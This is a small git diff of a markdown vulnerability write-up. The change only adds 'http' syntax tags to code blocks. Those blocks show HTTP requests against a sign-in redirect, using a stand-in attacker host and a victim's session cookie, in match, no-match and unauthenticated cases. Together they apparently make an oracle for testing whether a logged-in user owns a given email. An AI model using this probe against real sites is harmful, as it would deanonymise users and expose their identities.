@@ -79,7 +79,7 @@ candidateEmails.forEach(checkEmail);
 
 ### Match case
 
-```
+```http
 GET /signin?continue=https%3A%2F%2Fstatic.attacker.example.com%2F1x1.png&email=alice%40target.example.com HTTP/1.1
 Host: accounts.target.example.com
 Cookie: session=<alice_session>
@@ -92,7 +92,7 @@ Location: https://static.attacker.example.com/1x1.png
 
 ### No-match case
 
-```
+```http
 GET /signin?continue=https%3A%2F%2Fstatic.attacker.example.com%2F1x1.png&email=bob%40target.example.com HTTP/1.1
 Host: accounts.target.example.com
 Cookie: session=<alice_session>
@@ -106,7 +106,7 @@ Content-Type: text/html
 
 ### Unauthenticated case
 
-```
+```http
 GET /signin?continue=https%3A%2F%2Fstatic.attacker.example.com%2F1x1.png&email=alice%40target.example.com HTTP/1.1
 Host: accounts.target.example.com
 
